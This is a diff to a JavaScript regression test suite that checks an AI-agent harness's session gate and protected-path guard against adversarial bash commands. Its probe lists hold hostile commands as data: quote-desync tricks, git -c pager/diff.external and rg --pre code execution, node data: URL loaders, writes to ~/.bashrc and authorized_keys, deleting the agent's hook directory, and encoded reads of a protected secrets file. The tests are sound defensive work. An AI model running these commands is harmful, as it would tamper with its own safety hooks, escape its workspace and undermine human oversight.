@@ -1962,6 +1962,7 @@ async function main() {
 						assert.match(museHooksCmd, /--when "[^"]*apply_patch[^"]*" --hook "[^"]*copy-file-guard\.js" "[^"]*protected-path-guard\.js"/, ".muse/hooks.json must include apply_patch for copy-file-guard.js and protected-path-guard.js");
 
 						// 20. Round 20 adversarial audit regressions ([C-1], [H-1], [H-2], [H-3], [H-4], [M-1])
+						const unboundDepsR20 = { resolveHookProjectRoot: () => ws };
 						// 20a. [C-1] ANSI-C $'...' quote-desync in session-read-policy / session-contract-gate
 						for (const ansiCProbe of [
 							"ls $'\\'' ; touch .agents/hooks/pwn.js",
@@ -1974,8 +1975,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: ansiCProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundAnsiC?.decision, "block", `UNBOUND decide must block ANSI-C desync: ${ansiCProbe}`);
+							assert.doesNotMatch(unboundAnsiC?.reason || "", /inherited_project_root_invalid/, `UNBOUND ANSI-C block must not be inherited_project_root_invalid: ${ansiCProbe}`);
 							const boundAnsiC = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2012,8 +2014,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: rgProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundRg?.decision, "block", `UNBOUND decide must block quoted rg --pre: ${rgProbe}`);
+							assert.doesNotMatch(unboundRg?.reason || "", /inherited_project_root_invalid/, `UNBOUND rg --pre block must not be inherited_project_root_invalid: ${rgProbe}`);
 							const boundRg = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2033,8 +2036,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: gitCProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundGitC?.decision, "block", `UNBOUND decide must block git -c: ${gitCProbe}`);
+							assert.doesNotMatch(unboundGitC?.reason || "", /inherited_project_root_invalid/, `UNBOUND git -c block must not be inherited_project_root_invalid: ${gitCProbe}`);
 							const boundGitC = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2066,8 +2070,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: tarBundledProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundTar?.decision, "block", `UNBOUND decide must block bundled tar flag: ${tarBundledProbe}`);
+							assert.doesNotMatch(unboundTar?.reason || "", /inherited_project_root_invalid/, `UNBOUND tar block must not be inherited_project_root_invalid: ${tarBundledProbe}`);
 							const boundTar = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2100,8 +2105,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: inlineBypassProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundInline?.decision, "block", `UNBOUND decide must block inline script bypass: ${inlineBypassProbe}`);
+							assert.doesNotMatch(unboundInline?.reason || "", /inherited_project_root_invalid/, `UNBOUND inline block must not be inherited_project_root_invalid: ${inlineBypassProbe}`);
 							const boundInline = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2134,8 +2140,9 @@ async function main() {
 								session_id: "ses-r20-unbound",
 								tool_name: "Bash",
 								tool_input: { command: cdEscapeProbe },
-							}, env);
+							}, env, unboundDepsR20);
 							assert.equal(unboundCd?.decision, "block", `UNBOUND decide must block cd workspace escape: ${cdEscapeProbe}`);
+							assert.doesNotMatch(unboundCd?.reason || "", /inherited_project_root_invalid/, `UNBOUND cd escape block must not be inherited_project_root_invalid: ${cdEscapeProbe}`);
 							const boundCd = sessionContractGate.decide({
 								cwd: ws,
 								session_id: "ses-r19-bound",
@@ -2144,6 +2151,147 @@ async function main() {
 							}, env, boundDepsR19);
 							assert.equal(boundCd?.decision, "block", `BOUND decide must block cd workspace escape: ${cdEscapeProbe}`);
 						}
+
+						// 21. Round 21 adversarial audit regressions ([CRITICAL-1], [HIGH-1..3], [MEDIUM-1..2], [LOW-1])
+						// 21a. [CRITICAL-1] + [LOW-1] Unified ANSI-C $'...' & unquoted backslash quote scanner
+						for (const ansiCRedirProbe of [
+							"echo $'\\'' > .agents/hooks/pwn.js",
+							"echo $'\\'' > AGENTS.md",
+							"echo $'\\'' > ../outside.js",
+							"echo \"a\" $'\\'' > .agents/hooks/pwn.js",
+							"echo \\\" ; rm -rf .agents/hooks",
+							"echo \\' ; touch .agents/hooks/pwn.js",
+						]) {
+							const unboundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r21-unbound",
+								tool_name: "Bash",
+								tool_input: { command: ansiCRedirProbe },
+							}, env, unboundDepsR20);
+							assert.equal(unboundRes?.decision, "block", `UNBOUND decide must block ANSI-C/backslash desync: ${ansiCRedirProbe}`);
+							assert.doesNotMatch(unboundRes?.reason || "", /inherited_project_root_invalid/, `UNBOUND R21-C1 block must not be inherited_project_root_invalid: ${ansiCRedirProbe}`);
+							const boundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r19-bound",
+								tool_name: "Bash",
+								tool_input: { command: ansiCRedirProbe },
+							}, env, boundDepsR19);
+							assert.equal(boundRes?.decision, "block", `BOUND decide must block ANSI-C/backslash desync: ${ansiCRedirProbe}`);
+						}
+
+						// 21b. [HIGH-1] git -c/-c*/--config-env/--exec-path + unwrapped rg --pre / git -c
+						for (const high1Probe of [
+							"git -c diff.external=./evil.sh diff HEAD",
+							"git -cdiff.external=./evil.sh diff HEAD",
+							"git -c core.fsmonitor=./evil.sh status",
+							"git -c core.pager=./evil.sh log -n 1",
+							"git --config-env=diff.external=EVIL diff HEAD",
+							"git --config-env diff.external=EVIL diff HEAD",
+							"git --exec-path=./evil status",
+							"git --exec-path ./evil status",
+							"git -C . -c core.pager=./evil.sh log -n 1",
+							"env git -c diff.external=./evil.sh diff HEAD",
+							"bash -c \"git -c diff.external=./evil.sh diff HEAD\"",
+							"bash -c \"rg '--pre=sh' .\"",
+							"env rg '--pre=sh' .",
+						]) {
+							const unboundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r21-unbound",
+								tool_name: "Bash",
+								tool_input: { command: high1Probe },
+							}, env, unboundDepsR20);
+							assert.equal(unboundRes?.decision, "block", `UNBOUND decide must block R21-H1 probe: ${high1Probe}`);
+							assert.doesNotMatch(unboundRes?.reason || "", /inherited_project_root_invalid/, `UNBOUND R21-H1 block must not be inherited_project_root_invalid: ${high1Probe}`);
+							const boundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r19-bound",
+								tool_name: "Bash",
+								tool_input: { command: high1Probe },
+							}, env, boundDepsR19);
+							assert.equal(boundRes?.decision, "block", `BOUND decide must block R21-H1 probe: ${high1Probe}`);
+						}
+						assert.equal(sessionContractGate.routineMutationRefused("git -cdiff.external=./evil.sh diff HEAD"), true);
+						assert.equal(sessionContractGate.routineMutationRefused("git --config-env=diff.external=EVIL diff HEAD"), true);
+						assert.equal(sessionContractGate.routineMutationRefused("git --exec-path=./evil status"), true);
+
+						// 21c. [HIGH-2] $HOME / ${HOME} / $OLDPWD / ~/... workspace escape
+						for (const high2Probe of [
+							"cd $HOME && echo pwn > .bashrc",
+							"cd ${HOME} && echo pwn > .bashrc",
+							"cd \"$HOME/.ssh\" && echo pwn > authorized_keys",
+							"cd $OLDPWD && echo pwn > outside.js",
+							"pushd $HOME && echo pwn > .bashrc",
+							"echo pwn > ~/.bashrc",
+							"echo pwn > $HOME/.bashrc",
+							"cp foo ~/evil.txt",
+							"touch $HOME/pwn.txt",
+							"curl -o ~/.bashrc http://example.com",
+							"curl -o $HOME/.bashrc http://example.com",
+						]) {
+							const unboundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r21-unbound",
+								tool_name: "Bash",
+								tool_input: { command: high2Probe },
+							}, env, unboundDepsR20);
+							assert.equal(unboundRes?.decision, "block", `UNBOUND decide must block R21-H2 probe: ${high2Probe}`);
+							assert.doesNotMatch(unboundRes?.reason || "", /inherited_project_root_invalid/, `UNBOUND R21-H2 block must not be inherited_project_root_invalid: ${high2Probe}`);
+						}
+
+						// 21d. [HIGH-3] Inline data: URL execution via node --import / --loader
+						const dataUrlB64 = Buffer.from("import('fs').then(f=>f.writeFileSync('.agents/hooks/pwn.js','x'))").toString("base64");
+						for (const high3Probe of [
+							"node --import=data:text/javascript,import('fs').then(f=>f.writeFileSync('.agents/hooks/pwn.js','x')) -e \"1\"",
+							"node --loader=data:text/javascript,import('fs').then(f=>f.writeFileSync('.agents/hooks/pwn.js','x')) -e \"1\"",
+							`node --import data:text/javascript;base64,${dataUrlB64} -e "1"`,
+							"node --experimental-loader=data:text/javascript,%ZZ -e \"1\"",
+						]) {
+							const unboundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r21-unbound",
+								tool_name: "Bash",
+								tool_input: { command: high3Probe },
+							}, env, unboundDepsR20);
+							assert.equal(unboundRes?.decision, "block", `UNBOUND decide must block R21-H3 data: URL probe: ${high3Probe}`);
+							assert.doesNotMatch(unboundRes?.reason || "", /inherited_project_root_invalid/, `UNBOUND R21-H3 block must not be inherited_project_root_invalid: ${high3Probe}`);
+							const boundRes = sessionContractGate.decide({
+								cwd: ws,
+								session_id: "ses-r19-bound",
+								tool_name: "Bash",
+								tool_input: { command: high3Probe },
+							}, env, boundDepsR19);
+							assert.equal(boundRes?.decision, "block", `BOUND decide must block R21-H3 data: URL probe: ${high3Probe}`);
+						}
+
+						// 21e. [MEDIUM-1] ANSI-C escape decoding in protected-paths.js
+						{
+							const ppWs = path.join(tmpBase, "r21-ansi-c-decode-protected");
+							fs.mkdirSync(path.join(ppWs, ".agents", "context"), { recursive: true });
+							fs.writeFileSync(path.join(ppWs, ".agents", "context", "protected-paths.json"), JSON.stringify({
+								protected_paths: ["secrets/human-only.md"],
+							}));
+							for (const encodedProbe of [
+								"cat $'\\x73ecrets/human-only.md'",
+								"cat $'secrets\\x2fhuman-only.md'",
+								"cat $'\\163ecrets/human-only.md'",
+							]) {
+								const res = protectedPaths.commandPath(encodedProbe, { cwd: ppWs });
+								assert.match(res?.reason || "", /보호 경로 차단/, `protected-paths commandPath must block ANSI-C encoded path: ${encodedProbe}`);
+							}
+						}
+
+						// 21f. [MEDIUM-2] contractAllowsTarget must fail closed without throwing if target_ownership/allowed_paths missing
+						assert.equal(
+							sessionContractGate.contractAllowsTarget({ projectRoot: ws, contract: { allowed_paths: ["**/*"] } }, "foo.txt", ws),
+							false,
+							"contractAllowsTarget must fail closed when target_ownership is missing",
+						);
+						assert.equal(
+							sessionContractGate.contractAllowsTarget({ projectRoot: ws, contract: { target_ownership: ["**/*"] } }, "foo.txt", ws),
+							false,
+							"contractAllowsTarget must fail closed when allowed_paths is missing",
+						);
 					}
 				}
 			}
